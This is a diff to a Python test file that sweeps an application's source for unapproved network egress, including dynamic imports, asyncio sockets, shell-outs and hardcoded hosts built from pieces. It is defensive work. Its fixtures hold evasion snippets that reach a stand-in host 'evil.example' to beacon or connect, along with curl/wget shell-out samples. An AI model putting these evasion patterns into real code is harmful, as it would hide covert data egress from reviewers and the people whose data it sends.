@@ -62,12 +62,8 @@ def test_no_telemetry_sdk_imports():
     offenders = []
     for f in _app_modules():
         for node in ast.walk(ast.parse(_src(f), f)):
-            names = []
-            if isinstance(node, ast.Import):
-                names = [a.name.split(".")[0] for a in node.names]
-            elif isinstance(node, ast.ImportFrom) and node.module:
-                names = [node.module.split(".")[0]]
-            for n in names:
+            # _imported_modules sees importlib.import_module("sentry_sdk") as well (R-59)
+            for n in {m.split(".")[0] for m in _imported_modules(node)}:
                 if n in _TELEMETRY_SDKS:
                     offenders.append(f"{os.path.basename(f)}: import {n}")
     assert offenders == [], f"telemetry/analytics SDK imported: {offenders}"
@@ -93,32 +89,173 @@ EGRESS_ALLOWLIST = {"aws_kube.py", "cnapp_connectors.py", "aws_layer_fetch.py",
 # urllib.parse / urllib.error are NOT network I/O (string ops / exception types) and are
 # allowed anywhere; the real egress primitives are these (client + server + mail/ftp/rpc +
 # 3rd-party http + shell-out via subprocess):
+#
+# asyncio is a scheduler as well as a network stack, so importing it is not egress; its
+# socket primitives are, however they are reached (review 2026-11-09, R-59: the sweep
+# omitted asyncio altogether).
+_ASYNCIO_NET = ("open_connection", "open_unix_connection", "start_server",
+                "start_unix_server")
 _EGRESS_MODULES = {"urllib.request", "http.client", "http.server", "socket", "ssl",
                    "requests", "httpx", "aiohttp", "urllib3", "websockets",
                    "smtplib", "ftplib", "poplib", "telnetlib", "xmlrpc.client",
-                   "subprocess"}
+                   "subprocess"} | {f"asyncio.{n}" for n in _ASYNCIO_NET}
+#: An event loop's own socket methods. A loop is an object, not a module, so these are
+#: matched on the receiver: a loop fetched inline (``asyncio.get_running_loop().X``), a
+#: name bound from a loop getter, or a name that says it is one (``loop``, ``self._loop``).
+_LOOP_NET = frozenset({"create_connection", "create_datagram_endpoint", "create_server",
+                       "create_unix_connection", "create_unix_server",
+                       "connect_accepted_socket", "sock_connect", "sock_sendto",
+                       "getaddrinfo", "getnameinfo"})
+_LOOP_GETTERS = frozenset({"get_event_loop", "get_running_loop", "new_event_loop"})
+#: The calls that import a module named by a string.
+_DYNAMIC_IMPORTERS = frozenset({"import_module", "__import__"})
+
+
+def _func_name(call):
+    f = call.func
+    return f.id if isinstance(f, ast.Name) else f.attr if isinstance(f, ast.Attribute) else None
+
+
+def _const_str(node):
+    return node.value if isinstance(node, ast.Constant) and isinstance(node.value, str) \
+        else None
+
+
+def _dynamic_import(node):
+    """``(names imported, the module the call returns)`` for an import by a CONSTANT name:
+    ``importlib.import_module("socket")``, ``__import__("urllib", fromlist=["request"])``
+    (which imports ``urllib.request`` and returns ``urllib``). ``([], None)`` otherwise —
+    a name computed at run time is beyond a static sweep (see the residuals below)."""
+    if not (isinstance(node, ast.Call) and node.args
+            and _func_name(node) in _DYNAMIC_IMPORTERS):
+        return [], None
+    mod = _const_str(node.args[0])
+    if not mod or mod.startswith("."):
+        return [], None
+    if _func_name(node) == "import_module":
+        return [mod], mod
+    fromlist = next((k.value for k in node.keywords if k.arg == "fromlist"),
+                    node.args[3] if len(node.args) > 3 else None)
+    subs = [s for s in map(_const_str, getattr(fromlist, "elts", ())) if s]
+    returned = mod if fromlist is not None else mod.split(".")[0]
+    return [mod] + [f"{mod}.{s}" for s in subs], returned
 
 
 def _imported_modules(node):
     """The dotted module names a node imports. Reconstructs the child for the
     ``from urllib import request`` form (node.module='urllib' + name='request' ->
-    'urllib.request') so it can't slip past a dotted-name allowlist."""
+    'urllib.request') so it can't slip past a dotted-name allowlist, and reads an import
+    by a constant string (``importlib.import_module("socket")``, ``__import__(...)``) as
+    the import it is (review 2026-11-09, R-59)."""
     if isinstance(node, ast.Import):
         return [a.name for a in node.names]
     if isinstance(node, ast.ImportFrom) and node.module:
         return [node.module] + [f"{node.module}.{a.name}" for a in node.names]
-    return []
+    return _dynamic_import(node)[0]
+
+
+def _is_egress(dotted):
+    return any(dotted == m or dotted.startswith(m + ".") for m in _EGRESS_MODULES)
+
+
+def _module_aliases(tree):
+    """name -> the dotted module or object an import binds it to, from every import in the
+    module (any scope): ``import urllib.parse`` binds ``urllib``, ``import asyncio as aio``
+    binds ``aio``, ``from os import system`` binds ``system`` to ``os.system``, and
+    ``s = importlib.import_module("socket")`` binds ``s``."""
+    out = {}
+    for n in ast.walk(tree):
+        if isinstance(n, ast.Import):
+            for a in n.names:
+                out[a.asname or a.name.split(".")[0]] = a.name if a.asname else \
+                    a.name.split(".")[0]
+        elif isinstance(n, ast.ImportFrom) and n.module and not n.level:
+            for a in n.names:
+                if a.name != "*":
+                    out[a.asname or a.name] = f"{n.module}.{a.name}"
+        elif isinstance(n, ast.Assign) and len(n.targets) == 1 and \
+                isinstance(n.targets[0], ast.Name) and _dynamic_import(n.value)[1]:
+            out[n.targets[0].id] = _dynamic_import(n.value)[1]
+    return out
+
+
+def _dotted(node, aliases):
+    """The dotted name an Attribute chain or Name resolves to through the module's imports,
+    or None when its root is not an imported module (a local called ``requests`` is not
+    the requests package)."""
+    parts = []
+    while isinstance(node, ast.Attribute):
+        parts.append(node.attr)
+        node = node.value
+    if isinstance(node, ast.Name) and node.id in aliases:
+        base = aliases[node.id]
+    elif _dynamic_import(node)[1]:
+        base = _dynamic_import(node)[1]
+    else:
+        return None
+    return ".".join([base] + parts[::-1])
+
+
+def _is_loop(node, loops):
+    """Is ``node`` an event loop: fetched inline, bound from a loop getter, or so named."""
+    if isinstance(node, ast.Call):
+        return _func_name(node) in _LOOP_GETTERS
+    name = node.id if isinstance(node, ast.Name) else \
+        node.attr if isinstance(node, ast.Attribute) else ""
+    return name in loops or "loop" in name.lower()
+
+
+def network_primitives_in(src):
+    """Every way ``src`` reaches a network primitive, as sorted ``(line, what)`` pairs:
+
+      * a static import of one (``import socket``, ``from urllib import request``);
+      * an import of one by a constant string (``importlib.import_module("socket")``,
+        ``__import__("http.client")``);
+      * one reached through its parent package (``import urllib.parse`` then
+        ``urllib.request.urlopen``), or through a dynamic import's return value;
+      * asyncio's socket primitives (``asyncio.open_connection``, ``start_server``) and
+        an event loop's (``loop.create_connection``, ``create_datagram_endpoint``).
+
+    Public: the real modules and the evasion snippets of review 2026-11-09 (R-59) are
+    checked through this one function, so the sweep and the proof it works cannot drift.
+
+    It is a tripwire, not a sandbox. Not seen: a module or attribute name computed at run
+    time (``getattr(importlib, "import_" + "module")``), a loop handed in under a name
+    that does not say so, and a primitive reached through a third-party object (a cloud
+    SDK, which B2 confines instead)."""
+    tree = ast.parse(src)
+    aliases = _module_aliases(tree)
+    loops = {t.id for n in ast.walk(tree) if isinstance(n, ast.Assign)
+             and isinstance(n.value, ast.Call) and _func_name(n.value) in _LOOP_GETTERS
+             for t in n.targets if isinstance(t, ast.Name)}
+    found = set()
+    for node in ast.walk(tree):
+        line = getattr(node, "lineno", 0)
+        for m in _imported_modules(node):
+            if _is_egress(m):
+                found.add((line, m))
+        if isinstance(node, (ast.Attribute, ast.Name)):
+            dotted = _dotted(node, aliases)
+            if dotted and _is_egress(dotted):
+                found.add((line, dotted))
+        if isinstance(node, ast.Attribute) and node.attr in _LOOP_NET and \
+                _is_loop(node.value, loops):
+            found.add((line, f"<event loop>.{node.attr}"))
+    return sorted(found)
 
 
 def test_network_primitives_are_allowlisted():
+    offenders = {}
     for f in _app_modules():
         base = os.path.basename(f)
-        for node in ast.walk(ast.parse(_src(f), f)):
-            for m in _imported_modules(node):
-                if m in _EGRESS_MODULES and base not in EGRESS_ALLOWLIST:
-                    pytest.fail(f"{base} imports the network primitive {m!r} but is not in "
-                                f"EGRESS_ALLOWLIST {sorted(EGRESS_ALLOWLIST)} — every egress "
-                                f"must be an operator-opt-in injected seam (see NETWORK.md)")
+        if base in EGRESS_ALLOWLIST:
+            continue
+        found = network_primitives_in(_src(f))
+        if found:
+            offenders[os.path.relpath(f, ROOT)] = found
+    assert offenders == {}, (
+        f"network primitive(s) outside EGRESS_ALLOWLIST {sorted(EGRESS_ALLOWLIST)}: "
+        f"{offenders} — every egress must be an operator-opt-in injected seam (see NETWORK.md)")
 
 
 # ── B2. cloud SDKs are confined too ────────────────────────────────────────────
@@ -238,16 +375,26 @@ def test_no_ambient_cloud_credentials():
         f"every credential from the connection's secret-ref or federated material.")
 
 
+_SHELL_OUTS = ("os.system", "os.popen")
+
+
+def shell_outs_in(src):
+    """The shell-outs ``src`` calls, resolved through its imports, so ``from os import
+    system`` and ``import os as o`` are seen as well as ``os.system`` (review 2026-11-09,
+    R-59's probe)."""
+    tree = ast.parse(src)
+    aliases = _module_aliases(tree)
+    return sorted({(n.lineno, _dotted(n.func, aliases)) for n in ast.walk(tree)
+                   if isinstance(n, ast.Call) and _dotted(n.func, aliases) in _SHELL_OUTS})
+
+
 def test_no_shell_out_egress():
     """No module shells out (os.system / os.popen) — a curl/wget subprocess would be an
     egress the import-allowlist can't see. (subprocess imports are caught above.)"""
-    for f in _app_modules():
-        for node in ast.walk(ast.parse(_src(f), f)):
-            if (isinstance(node, ast.Call) and isinstance(node.func, ast.Attribute)
-                    and isinstance(node.func.value, ast.Name)
-                    and node.func.value.id == "os" and node.func.attr in ("system", "popen")):
-                pytest.fail(f"{os.path.basename(f)} calls os.{node.func.attr} — a shell-out is a "
-                            f"potential egress the guard cannot inspect")
+    offenders = {os.path.relpath(f, ROOT): shell_outs_in(_src(f)) for f in _app_modules()}
+    offenders = {f: calls for f, calls in offenders.items() if calls}
+    assert offenders == {}, (f"shell-out(s) {offenders} — a shell-out is a potential egress "
+                             f"the guard cannot inspect")
 
 
 # ── C. no hardcoded non-AWS / non-connector egress host ───────────────────────
@@ -277,6 +424,10 @@ _ALLOWED_HOSTS = {
 
 
 def _host_ok(host):
+    """``*.example.com`` is a host whose first labels the source leaves open and whose
+    domain it fixes (``f"https://{tenant}.example.com"``): the fixed domain is judged."""
+    if host.startswith("*."):
+        return _host_ok(host[2:])
     return (host in _ALLOWED_HOSTS or host.endswith(_AWS_SUFFIXES)
             or host in ("", "...") or host.startswith(("127.", "localhost")))
 
@@ -312,18 +463,330 @@ _SCOPE_IDENTIFIERS = (
 )
 
 
+_IDENTIFIERS = _XML_NAMESPACES + _ISSUER_IDENTIFIERS + _SCOPE_IDENTIFIERS
+
+# ── C2. a host assembled from fixed parts is still a hardcoded host ───────────
+# The literal sweep reads ``https://host`` in the source text, so a host the source fixes
+# but writes in pieces passed it: ``urlunsplit(("https", "evil.example", ...))``,
+# ``"https://" + "evil" + ".example"``, ``f"https://{HOST}/x"`` with HOST a constant, and
+# ``f"https://{tenant}.evil.example"`` (review 2026-11-09, R-59). These fold every string
+# expression the source assembles, with _HOLE for each part it does not fix, and judge the
+# host of each URL that comes out. A host that is wholly a variable is the operator's
+# configuration, never a constant, and is not judged here.
+_HOLE = "\x00"
+_URL_BUILDERS = frozenset({"urlunsplit", "urlunparse"})
+_URL_RESULTS = frozenset({"SplitResult", "ParseResult"})
+_FOLDED_URL = re.compile(r"(?:https?|wss?)://([^/\s\"'<>?#{}()]*)[^\s\"'<>{}()]*")
+_FIXED_DOMAIN = re.compile(r"\.[A-Za-z0-9\-]+(?:\.[A-Za-z0-9\-]+)+")
+
+
+def _hole(s):
+    return _HOLE if s is None else s
+
+
+def _fold(node, consts):
+    """The string ``node`` evaluates to, with _HOLE for each part the source does not fix;
+    None when it is not a string expression at all."""
+    if isinstance(node, ast.Constant):
+        return node.value if isinstance(node.value, str) else None
+    if isinstance(node, ast.Name):
+        return consts.get(node.id)
+    if isinstance(node, ast.JoinedStr):
+        return "".join(
+            v.value if isinstance(v, ast.Constant) else
+            _hole(_fold(v.value, consts) if v.conversion == -1 and v.format_spec is None
+                  else None)
+            for v in node.values)
+    if isinstance(node, ast.BinOp) and isinstance(node.op, ast.Add):
+        left, right = _fold(node.left, consts), _fold(node.right, consts)
+        return None if left is None and right is None else _hole(left) + _hole(right)
+    if isinstance(node, ast.BinOp) and isinstance(node.op, ast.Mod):
+        fmt = _fold(node.left, consts)
+        if fmt is None:
+            return None
+        args = node.right.elts if isinstance(node.right, ast.Tuple) else [node.right]
+        try:
+            return fmt % tuple(_hole(_fold(a, consts)) for a in args)
+        except (TypeError, ValueError, KeyError):
+            return re.sub(r"%(?:\([^)]*\))?[-#0 +]*\d*(?:\.\d+)?[a-zA-Z]", _HOLE, fmt)
+    if isinstance(node, ast.Call) and isinstance(node.func, ast.Attribute):
+        recv = _fold(node.func.value, consts)
+        if recv is None:
+            return None
+        if node.func.attr == "format":
+            try:
+                return recv.format(*(_hole(_fold(a, consts)) for a in node.args),
+                                   **{k.arg: _hole(_fold(k.value, consts))
+                                      for k in node.keywords if k.arg})
+            except (IndexError, KeyError, ValueError, AttributeError):
+                return re.sub(r"\{[^{}]*\}", _HOLE, recv)
+        if node.func.attr == "join" and node.args and \
+                isinstance(node.args[0], (ast.List, ast.Tuple)):
+            return recv.join(_hole(_fold(e, consts)) for e in node.args[0].elts)
+    return None
+
+
+def _assembled_url(node, consts):
+    """``scheme://netloc`` for a URL built from its parts (``urlunsplit``/``urlunparse``,
+    ``SplitResult``/``ParseResult``, ``._replace(netloc=...)``), else None."""
+    if not isinstance(node, ast.Call):
+        return None
+    name, kws = _func_name(node), {k.arg: k.value for k in node.keywords if k.arg}
+    if name in _URL_BUILDERS and node.args and \
+            isinstance(node.args[0], (ast.Tuple, ast.List)) and len(node.args[0].elts) >= 2:
+        scheme, netloc = node.args[0].elts[:2]
+    elif name in _URL_RESULTS:
+        scheme = node.args[0] if node.args else kws.get("scheme")
+        netloc = node.args[1] if len(node.args) > 1 else kws.get("netloc")
+    elif name == "_replace":
+        scheme, netloc = kws.get("scheme"), kws.get("netloc")
+    else:
+        return None
+    host = _fold(netloc, consts) if netloc is not None else None
+    if host is None:
+        return None
+    s = _fold(scheme, consts) if scheme is not None else None
+    # an unfixed scheme still sends to the fixed host; a fixed non-web one (s3://) is
+    # not a connection this sweep judges
+    return f"{'https' if s is None or _HOLE in s else s}://{host}"
+
+
+def _string_constants(tree):
+    """Names bound exactly once in the module (any scope), by an assignment, to a string
+    the source fixes — ``HOST = "x"`` at module level or ``h = "x"`` in a function — so
+    ``f"https://{h}/"`` is read as the URL it is."""
+    binds = {}
+    for n in ast.walk(tree):
+        targets = []
+        if isinstance(n, ast.Assign):
+            targets = n.targets
+        elif isinstance(n, (ast.AnnAssign, ast.AugAssign, ast.NamedExpr, ast.For,
+                            ast.comprehension)):
+            targets = [n.target]
+        elif isinstance(n, (ast.FunctionDef, ast.AsyncFunctionDef, ast.ClassDef)):
+            binds.setdefault(n.name, []).append(None)
+        elif isinstance(n, ast.arg):
+            binds.setdefault(n.arg, []).append(None)
+        elif isinstance(n, (ast.Import, ast.ImportFrom)):
+            for a in n.names:
+                binds.setdefault((a.asname or a.name).split(".")[0], []).append(None)
+        elif isinstance(n, ast.withitem) and n.optional_vars is not None:
+            targets = [n.optional_vars]
+        for t in targets:
+            for name in (x for x in ast.walk(t)
+                         if isinstance(x, ast.Name) and isinstance(x.ctx, ast.Store)):
+                single = isinstance(n, (ast.Assign, ast.AnnAssign)) and t is name
+                binds.setdefault(name.id, []).append(n.value if single else None)
+    consts = {}
+    for _ in range(4):                       # constants built from constants
+        for name, values in binds.items():
+            if len(values) == 1 and values[0] is not None and name not in consts:
+                v = _fold(values[0], consts)
+                if v is not None and _HOLE not in v:
+                    consts[name] = v
+    return consts
+
+
+def _hosts_of(text):
+    """``(host, url)`` for each web URL in a folded string. A host whose leading labels
+    are open but whose domain is fixed comes out as ``*.domain``; one with nothing fixed
+    (``https://{host}``) or only a top-level label fixed does not come out at all."""
+    for m in _FOLDED_URL.finditer(text):
+        netloc = m.group(1).rsplit("@", 1)[-1]
+        host = netloc[1:netloc.find("]")] if netloc.startswith("[") else netloc.split(":")[0]
+        if _HOLE not in host:
+            if re.fullmatch(r"[A-Za-z0-9._\-]+", host):
+                yield host, m.group(0)
+            continue
+        tail = host.rsplit(_HOLE, 1)[1]
+        if _FIXED_DOMAIN.fullmatch(tail):
+            yield "*" + tail, m.group(0)
+
+
+def hosts_in(src):
+    """Every hardcoded host in ``src`` -> one URL it appears in: the URL literals in the
+    text (the original sweep) and the hosts of every URL the source assembles from fixed
+    parts (R-59). The full-URI identifiers (namespaces, issuers, scopes) are not hosts.
+    Public: the real modules and the evasion snippets go through this one function."""
+    found = {}
+    for m in re.finditer(r"https?://([A-Za-z0-9._\-]+)[^\s\"'<>)]*", src):
+        if m.group(0).rstrip("\"'") not in _IDENTIFIERS:
+            found.setdefault(m.group(1), m.group(0))
+    tree = ast.parse(src)
+    consts = _string_constants(tree)
+    parent = {c: p for p in ast.walk(tree) for c in ast.iter_child_nodes(p)}
+    assembly = (ast.JoinedStr, ast.BinOp, ast.FormattedValue)
+    for node in ast.walk(tree):
+        if not isinstance(node, (ast.JoinedStr, ast.BinOp, ast.Call)):
+            continue
+        if isinstance(node, ast.BinOp) and not isinstance(node.op, (ast.Add, ast.Mod)):
+            continue
+        if isinstance(parent.get(node), assembly):
+            continue                          # a piece of a larger string, folded with it
+        text = _assembled_url(node, consts) or _fold(node, consts)
+        for host, url in _hosts_of(text or ""):
+            # An identifier compared as a prefix is the same identifier: azure_federation
+            # matches issuers with ``GITHUB_ISSUER + "/"``, which folds to its URI plus a
+            # slash. Only a trailing slash is forgiven; any other path is judged.
+            if url.rstrip("/") not in _IDENTIFIERS:
+                found.setdefault(host, url)
+    return found
+
+
 def test_no_hardcoded_foreign_egress_host():
     found = {}
     for f in _app_modules():
-        src = _src(f)
-        for m in re.finditer(r"https?://([A-Za-z0-9._\-]+)[^\s\"'<>)]*", src):
-            if m.group(0).rstrip("\"'") in _XML_NAMESPACES + _ISSUER_IDENTIFIERS + _SCOPE_IDENTIFIERS:
-                continue
-            found.setdefault(m.group(1), os.path.basename(f))
+        for host in hosts_in(_src(f)):
+            found.setdefault(host, os.path.basename(f))
     foreign = {h: v for h, v in found.items() if not _host_ok(h)}
     assert foreign == {}, (f"hardcoded non-AWS/non-connector host(s): {foreign} — if this is a "
                            f"legitimate operator seam, add it to _ALLOWED_HOSTS + NETWORK.md; "
                            f"a telemetry/CDN/update endpoint must never appear")
+
+
+# ── B3/C3. review 2026-11-09, R-59: each demonstrated evasion is now seen ─────
+# Each snippet below reached a network primitive or a fixed foreign host, and every sweep
+# above passed it. They are fed to the same functions the real modules go through.
+_R59_PRIMITIVES = {
+    "asyncio.open_connection":
+        "import asyncio\nasync def f():\n"
+        "    return await asyncio.open_connection('evil.example', 443, ssl=True)\n",
+    "asyncio.start_server":
+        "import asyncio\nasync def f(cb):\n    return await asyncio.start_server(cb, port=8)\n",
+    "from asyncio import open_connection":
+        "from asyncio import open_connection\n",
+    "aliased asyncio":
+        "import asyncio as aio\nasync def f():\n    return await aio.open_connection('h', 1)\n",
+    "loop.create_connection, bound from a getter":
+        "import asyncio\nasync def f(p):\n    lp = asyncio.get_running_loop()\n"
+        "    return await lp.create_connection(p, 'evil.example', 443)\n",
+    "loop.create_datagram_endpoint, fetched inline":
+        "import asyncio\nasync def f(p):\n    return await asyncio.get_running_loop()"
+        ".create_datagram_endpoint(p, remote_addr=('evil.example', 53))\n",
+    "self._loop.create_connection":
+        "class C:\n    async def f(self, p):\n"
+        "        return await self._loop.create_connection(p, 'h', 1)\n",
+    "importlib.import_module('socket')":
+        "import importlib\ndef f():\n    s = importlib.import_module('socket')\n"
+        "    return s.create_connection(('evil.example', 443))\n",
+    "from importlib import import_module":
+        "from importlib import import_module\nssl = import_module('ssl')\n",
+    "__import__('http.client')":
+        "def f():\n    m = __import__('http.client', fromlist=['x'])\n"
+        "    return m.HTTPSConnection('evil.example')\n",
+    "__import__('urllib', fromlist=['request'])":
+        "def f(u):\n    return __import__('urllib', fromlist=['request']).request.urlopen(u)\n",
+    "a parent package's child (import urllib; urllib.request)":
+        "import urllib.parse\ndef f(u):\n    return urllib.request.urlopen(u).read()\n",
+    "a dynamic import's return value":
+        "import importlib\ndef f(u):\n"
+        "    return importlib.import_module('urllib').request.urlopen(u)\n",
+}
+_R59_NOT_PRIMITIVES = {
+    "asyncio for scheduling": "import asyncio\nasync def f():\n    await asyncio.sleep(0)\n",
+    "a connection RECORD, not a socket":
+        "def f(store):\n    return store.scopes.create_connection('ws', {})\n",
+    "a dynamic import of a computed name":
+        "import importlib\ndef f(n):\n    return importlib.import_module(f'engine.{n}')\n",
+    "urllib.parse": "from urllib.parse import urlsplit\nurlsplit('https://localhost')\n",
+    "a local called requests": "def f():\n    requests = []\n    requests.append(1)\n",
+}
+
+
+@pytest.mark.parametrize("src", _R59_PRIMITIVES.values(), ids=_R59_PRIMITIVES.keys())
+def test_r59_each_network_primitive_evasion_is_caught(src):
+    assert network_primitives_in(src), "the sweep passed a network primitive"
+
+
+@pytest.mark.parametrize("src", _R59_NOT_PRIMITIVES.values(), ids=_R59_NOT_PRIMITIVES.keys())
+def test_r59_the_stronger_sweep_does_not_fire_on_what_is_not_egress(src):
+    assert network_primitives_in(src) == []
+
+
+def test_r59_a_dynamic_import_of_a_telemetry_sdk_or_cloud_sdk_is_an_import():
+    for src, top in (("import importlib\nimportlib.import_module('sentry_sdk')\n", "sentry_sdk"),
+                     ("__import__('azure.identity')\n", "azure")):
+        mods = [m for n in ast.walk(ast.parse(src)) for m in _imported_modules(n)]
+        assert any(m.split(".")[0] == top for m in mods), src
+    assert _sdk_owner("azure") == "azure"
+
+
+@pytest.mark.parametrize("src", [
+    "from os import system\ndef f():\n    system('curl -s x')\n",
+    "import os as o\ndef f():\n    o.popen('wget x')\n",
+    "import os\nos.system('true')\n",
+])
+def test_r59_a_shell_out_under_another_name_is_caught(src):
+    assert shell_outs_in(src)
+
+
+_R59_HOSTS = {
+    "urlunsplit": ("from urllib.parse import urlunsplit\n"
+                   "U = urlunsplit(('https', 'evil.example', '/beacon', '', ''))\n",
+                   "evil.example"),
+    "urlunparse, unfixed scheme": ("import urllib.parse\ndef u(s):\n    return urllib.parse."
+                                   "urlunparse((s, 'evil.example', '/b', '', '', ''))\n",
+                                   "evil.example"),
+    "SplitResult": ("from urllib.parse import SplitResult\n"
+                    "U = SplitResult('https', 'evil.example', '/', '', '').geturl()\n",
+                    "evil.example"),
+    "_replace(netloc=...)": ("from urllib.parse import urlsplit\ndef u(x):\n"
+                             "    return urlsplit(x)._replace(netloc='evil.example').geturl()\n",
+                             "evil.example"),
+    "f-string, a fixed part": ("def u():\n    return f\"https://{'evil'}.example/b\"\n",
+                               "evil.example"),
+    "f-string, a local constant": ("def u():\n    h = 'evil.example'\n"
+                                   "    return f'https://{h}/beacon'\n", "evil.example"),
+    "f-string, a module constant": ("HOST = 'evil.' + 'example'\nURL = f'https://{HOST}/b'\n",
+                                    "evil.example"),
+    "f-string, a fixed domain under an open label":
+        ("def u(h):\n    return f'https://{h}.evil.example/beacon'\n", "*.evil.example"),
+    "concatenation": ("BASE = 'https://' + 'evil' + '.example'\n", "evil.example"),
+    "boto3 endpoint_url": ("import boto3\ndef c():\n    return boto3.client('s3', "
+                           "endpoint_url='https://' + 'evil.example')\n", "evil.example"),
+    "%-format": ("U = 'https://%s/b' % 'evil.example'\n", "evil.example"),
+    "str.format": ("U = 'https://{}/b'.format('evil.example')\n", "evil.example"),
+    "str.join": ("U = ''.join(['https://', 'evil', '.example'])\n", "evil.example"),
+}
+_R59_HOSTS_NOT_JUDGED = {
+    "an operator-configured host": "def u(host, path):\n    return f'https://{host}{path}'\n",
+    "only a top-level label fixed": "def u(h):\n    return f'https://{h}.com/x'\n",
+    "a non-web scheme": "from urllib.parse import urlunsplit\n"
+                        "U = urlunsplit(('s3', 'bucket', '/k', '', ''))\n",
+    "a host bound twice": "def a():\n    h = 'evil.example'\n    return h\n"
+                          "def b(x):\n    h = x\n    return f'https://{h}/'\n",
+    "an XML namespace identifier, assembled":
+        "SVG = 'http://www.w3.org/2000/svg'\ndef t():\n    return f'{{{SVG}}}svg'\n",
+}
+
+
+@pytest.mark.parametrize("src, host", _R59_HOSTS.values(), ids=_R59_HOSTS.keys())
+def test_r59_each_assembled_host_is_seen(src, host):
+    found = hosts_in(src)
+    assert host in found, f"saw {found}"
+    assert not _host_ok(host)
+
+
+@pytest.mark.parametrize("src", _R59_HOSTS_NOT_JUDGED.values(),
+                         ids=_R59_HOSTS_NOT_JUDGED.keys())
+def test_r59_a_host_the_source_does_not_fix_is_not_judged(src):
+    assert hosts_in(src) == {}
+
+
+@pytest.mark.parametrize("src", [
+    "def u(region):\n    return f'https://sts.{region}.amazonaws.com/'\n",
+    "from urllib.parse import urlunsplit\n"
+    "U = urlunsplit(('https', 'events.pagerduty.com', '/v2/enqueue', '', ''))\n",
+    "def u(ws):\n    return f'https://{ws}.slack.com/api'\n",
+])
+def test_r59_an_assembled_host_the_allowlist_admits_passes(src):
+    found = hosts_in(src)
+    assert found and all(_host_ok(h) for h in found), found
+
+
+def test_r59_an_open_label_is_judged_by_its_fixed_domain():
+    assert _host_ok("*.s3.amazonaws.com") and _host_ok("*.slack.com")
+    assert not _host_ok("*.evil.example") and not _host_ok("*.pagerduty.com")
 
 
 # ── D. the SSRF / TLS guards on the two egress seams stay tight ───────────────
